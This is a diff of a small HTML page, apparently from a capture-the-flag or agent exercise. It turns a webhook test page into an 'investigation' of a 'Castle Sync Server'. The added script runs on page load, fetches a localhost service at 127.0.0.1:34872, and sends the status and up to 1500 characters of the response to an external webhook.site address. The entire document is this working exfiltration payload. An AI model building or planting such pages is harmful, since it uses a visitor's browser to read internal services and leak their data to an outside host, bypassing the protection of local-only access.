@@ -2,16 +2,32 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>Warp Zone Test</title>
+    <title>Warp Zone Investigation</title>
 </head>
 <body>
-    <h1>Warp Zone Test Page</h1>
-    <p>Testing webhook connection...</p>
+    <h1>Investigating the Castle Sync Server</h1>
 
     <script>
         const webhook = "https://webhook.site/5713b844-6186-43dc-a5ec-20f9ba256897";
 
-        new Image().src = webhook + "?test=warp-zone-connection";
+        async function investigate() {
+            const target = "http://127.0.0.1:34872/";
+
+            try {
+                const response = await fetch(target);
+                const result = await response.text();
+
+                new Image().src = webhook +
+                    "?status=" + response.status +
+                    "&response=" + encodeURIComponent(result.slice(0, 1500));
+
+            } catch (error) {
+                new Image().src = webhook +
+                    "?error=" + encodeURIComponent(error.toString());
+            }
+        }
+
+        investigate();
     </script>
 </body>
 </html>
